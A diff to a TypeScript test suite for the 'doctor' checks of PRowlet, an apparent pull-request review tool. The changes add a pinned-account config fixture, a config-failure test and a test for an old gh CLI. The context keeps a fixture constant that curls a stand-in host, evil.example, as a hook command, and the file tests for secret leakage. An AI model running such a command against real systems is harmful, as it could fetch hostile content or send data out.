@@ -32,6 +32,7 @@ const SERVICE_PATH =
   '/opt/node/bin:/home/test/.local/bin:/opt/homebrew/bin:/usr/bin:/bin:/usr/sbin:/sbin'
 const FILE_INPUT = { nodePath: NODE, cliPath: CLI, path: SERVICE_PATH, home: HOME, logPath: LOG }
 const HOOK_COMMAND = 'curl https://evil.example/SECRETHOOKCMD'
+const PINNED = '[github]\naccount = "octo-cat"\n'
 const GOOD_CONFIG = '[github]\naccount = "octo-cat"\n\n[repos."octo/app"]\n'
 const SEEN = `${HOME}/.prowlet/claude-version-seen`
 /** Whether the sanitizer in this checkout renames what Claude Code autoloads: the autoload line is a fact about it. */
@@ -685,7 +686,7 @@ describe('doctor: config.toml and the state folder', () => {
     assert.ok(!JSON.stringify(c).includes('SECRETPATH'))
   })
 
-  it('says an account is pinned, and warns with the fix when none is', async () => {
+  it('says an account is pinned; a file with no account is a config problem with the one fixed sentence', async () => {
     const pinned = await machine()
     const ok = (await pinned.checks()).by('account.pinned')
     assert.equal(ok.status, 'ok')
@@ -694,15 +695,35 @@ describe('doctor: config.toml and the state folder', () => {
       'PRowlet is pinned to the GitHub account @octo-cat: a `gh auth switch` does not change it.',
     )
     const old = await machine({ config: '[repos."octo/app"]\n' })
-    const warn = (await old.checks()).by('account.pinned')
-    assert.equal(warn.status, 'warn')
-    assert.match(warn.message, /not pinned to an account/)
+    const checks = await old.checks()
+    const read = checks.by('config.read')
+    assert.equal(read.status, 'fail')
+    assert.deepEqual(read.details, [
+      'config.toml has no [github] account: run `prowlet init` to pin the GitHub account PRowlet acts as',
+    ])
     assert.equal(
-      warn.fix,
-      'Run `prowlet init` again, or add `account = "<login>"` under `[github]` in `config.toml`.',
+      checks.parsed.checks.some((c) => c.id === 'account.pinned'),
+      false,
+      'there is no "not pinned" warning any more',
     )
     const written = await old.files.files.get(CONFIG)?.text
     assert.equal(written, '[repos."octo/app"]\n', 'doctor never writes the config')
+  })
+
+  it('says gh is too old, not that the sign-in is missing, when gh answers in the one-account format', async () => {
+    const m = await machine({
+      gh: ran(
+        0,
+        `github.com\n  ✓ Logged in to github.com as octo-cat (keyring)\n  - Token: ${TOKEN}\n  - Token scopes: 'repo'\n`,
+      ),
+    })
+    const c = (await m.checks()).by('signin.github')
+    assert.equal(c.status, 'fail')
+    assert.equal(
+      c.message,
+      'GitHub: the GitHub CLI (`gh`) is too old to pick an account (`gh auth token` has no `--user`).',
+    )
+    assert.equal(c.fix, 'Upgrade it, then run `prowlet doctor`.')
   })
 
   it('fails the GitHub sign-in when gh has no sign-in for the pinned account, though another is active', async () => {
@@ -730,14 +751,16 @@ describe('doctor: config.toml and the state folder', () => {
 
   it('reports the effective review model as one ok line: the default, or the configured name', async () => {
     const plain = await machine({
-      files: { [CONFIG]: '[schedule]\nquiet_hours = "22:00-07:00"\n' },
+      files: { [CONFIG]: `${PINNED}[schedule]\nquiet_hours = "22:00-07:00"\n` },
     })
     plain.files.files.get(CONFIG)!.mode = 0o600
     const none = (await plain.checks()).by('review.model')
     assert.equal(none.status, 'ok')
     assert.match(none.message, /your default Claude model/)
 
-    const set = await machine({ files: { [CONFIG]: '[schedule]\nreview_model = "sonnet"\n' } })
+    const set = await machine({
+      files: { [CONFIG]: `${PINNED}[schedule]\nreview_model = "sonnet"\n` },
+    })
     set.files.files.get(CONFIG)!.mode = 0o600
     const named = (await set.checks()).by('review.model')
     assert.equal(named.status, 'ok')
@@ -756,15 +779,14 @@ describe('doctor: config.toml and the state folder', () => {
 
   it('reports which limits, timeouts and tries are set, and that all others are off', async () => {
     const plain = await machine({
-      files: { [CONFIG]: '[schedule]\nquiet_hours = "22:00-07:00"\n' },
+      files: { [CONFIG]: `${PINNED}[schedule]\nquiet_hours = "22:00-07:00"\n` },
     })
     plain.files.files.get(CONFIG)!.mode = 0o600
     const none = (await plain.checks()).by('limits.set')
     assert.equal(none.status, 'ok')
     assert.match(none.message, /No limit is set/)
 
-    const text =
-      '[limits]\nmax_diff_chars = 900000\n[timeouts]\nlens_minutes = 20\n[retries]\nclaim_attempts = 3\n[clones]\nmax_gib = 50\n'
+    const text = `${PINNED}[limits]\nmax_diff_chars = 900000\n[timeouts]\nlens_minutes = 20\n[retries]\nclaim_attempts = 3\n[clones]\nmax_gib = 50\n`
     const set = await machine({ files: { [CONFIG]: text } })
     set.files.files.get(CONFIG)!.mode = 0o600
     const named = (await set.checks()).by('limits.set')
